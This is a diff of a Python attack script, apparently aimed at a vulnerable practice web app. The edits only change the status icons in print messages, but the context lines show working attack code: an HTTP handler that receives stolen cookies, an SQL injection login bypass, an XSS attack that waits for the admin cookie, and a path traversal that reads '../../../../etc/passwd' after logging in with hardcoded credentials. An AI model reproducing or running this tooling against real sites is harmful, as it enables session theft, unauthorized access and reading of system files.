@@ -18,7 +18,7 @@ class StealHandler(BaseHTTPRequestHandler):
         query = urllib.parse.parse_qs(parsed.query)
         cookie = query.get('cookie', [''])[0]
         cookie_received = cookie
-        print(f"\n[🍪] Stolen cookie: {cookie}")
+        print(f"\n[*] Stolen cookie: {cookie}")
         self.send_response(200)
         self.end_headers()
         self.wfile.write(b"OK")
@@ -58,9 +58,9 @@ def sqli_attack(auto=False):
     if "Welcome" in r.text:
         match = re.search(r"Welcome, ([a-zA-Z0-9_]+)", r.text)
         user = match.group(1) if match else "unknown"
-        print(f"[+] SQL Injection SUCCESS! Logged in as: {user}")
+        print(f"[✅] SQL Injection SUCCESS! Logged in as: {user}")
     else:
-        print("[-] SQL Injection failed.")
+        print("[❌] SQL Injection failed.")
 
 # === XSS attack ===
 def xss_attack(auto=False):
@@ -89,7 +89,7 @@ def xss_attack(auto=False):
     if cookie_received:
         print(f"[✅] Admin cookie stolen: {cookie_received}")
     else:
-        print("[⏰] Timeout — no cookie received.")
+        print("[❌] Timeout — no cookie received.")
 
 # === Path Traversal Attack ===
 def path_traversal_attack(auto=False):
@@ -99,7 +99,7 @@ def path_traversal_attack(auto=False):
     login_response = session.post(f"{target}/index.php", data={"username": "alice", "password": "wonderland"})
 
     if "Welcome" not in login_response.text:
-        print("[-] Login failed. Cannot proceed with path traversal.")
+        print("[❌] Login failed. Cannot proceed with path traversal.")
         return
 
     payload = "../../../../etc/passwd" if auto else input("Enter file path to attempt traversal: ")
@@ -110,10 +110,10 @@ def path_traversal_attack(auto=False):
     r = session.get(url)
 
     if r.status_code == 200 and "Note not found" not in r.text:
-        print("[+] Possible Path Traversal Success:")
+        print("[✅] Possible Path Traversal Success:")
         print(r.text)
     else:
-        print("[-] Path traversal failed or blocked.")
+        print("[❌] Path traversal failed or blocked.")
 
 # === Interactive Menu ===
 def menu():
